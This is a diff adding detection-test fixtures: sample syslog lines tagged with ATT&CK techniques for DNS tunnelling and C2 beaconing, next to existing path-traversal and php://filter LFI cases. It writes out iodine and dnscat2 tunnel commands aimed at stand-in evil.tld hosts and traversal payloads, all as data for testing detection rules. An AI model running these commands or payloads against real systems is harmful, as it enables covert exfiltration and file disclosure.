@@ -1611,4 +1611,18 @@ export const SCENARIOS: Scenario[] = [
   // ── 2.1229.0 — LFI and path traversal ─────────────────────────────────
   { technique: "T1190", desc: "Traversal to /etc/passwd inside a request parameter", line: "<14>Aug 31 17:00:04 web01 nginx: GET /view.php?file=../../../../etc/passwd HTTP/1.1 200 4120" },
   { technique: "T1190", desc: "php://filter wrapper reading source through an include parameter", line: "<14>Aug 31 17:00:05 web01 nginx: GET /index.php?page=php://filter/convert.base64-encode/resource=config HTTP/1.1 200" },
+
+  // ── 2.1232.0 — DNS tunnelling and C2 beaconing ────────────────────────
+  // The record type stopped being sufficient on its own, so the long-label
+  // conjunction has to carry BIND's spelling as well as the key-value and JSON
+  // ones. Each of these is a format a real resolver emits, not an invention.
+  { technique: "T1071.004", desc: "Encoded 43-character label asked as TXT in BIND's query log", line: "<134>Sep  1 09:00:01 resolver named[912]: client @0x7f 10.0.0.9#41238 (x.tunnel.evil.tld): query: aGVsbG93b3JsZHRoaXNpc2V4ZmlsdHJhdGVkZGF0YQ.tunnel.evil.tld IN TXT + (10.0.0.53)" },
+  { technique: "T1071.004", desc: "Encoded label asked as NULL in a key-value firewall export", line: "<134>Sep  1 09:00:02 fw01 kernel: ACCEPT IN=eth0 SRC=10.0.0.9 DST=203.0.113.9 dns_query=aGVsbG93b3JsZHRoaXNpc2V4ZmlsdHJhdGVk.evil.tld qtype=NULL" },
+  { technique: "T1048", desc: "iodine, the DNS tunnel client, invoked with a server domain", line: "<134>Sep  1 09:00:03 host01 bash[4410]: iodine -f -P secret tunnel.evil.tld" },
+  { technique: "T1048", desc: "dnscat2 launched against an attacker-controlled resolver", line: "<134>Sep  1 09:00:04 host01 bash[4411]: dnscat2 --dns server=evil.tld,port=53" },
+  // Beaconing: the destination side. A netfilter line writes DPT=, which the
+  // port branch inherited from the retired rule could not read.
+  { technique: "T1071", desc: "Allowed outbound connection to a dynamic-DNS host", line: "<134>Sep  1 09:10:01 fw01 kernel: ACCEPT IN=eth0 SRC=10.0.0.11 DST=203.0.113.44 PROTO=TCP DPT=443 host=malware-cdn.duckdns.org connect" },
+  { technique: "T1071", desc: "Established connection to a Metasploit default handler port", line: "<134>Sep  1 09:10:02 fw01 kernel: ACCEPT IN=eth0 SRC=10.0.0.13 DST=198.51.100.7 PROTO=TCP DPT=4444 connect established" },
+  { technique: "T1071", desc: "Established connection to a Cobalt Strike team-server port", line: "<134>Sep  1 09:10:03 fw01 kernel: ACCEPT IN=eth0 SRC=10.0.0.16 DST=203.0.113.90 PROTO=TCP DPT=50050 connect established" },
 ];
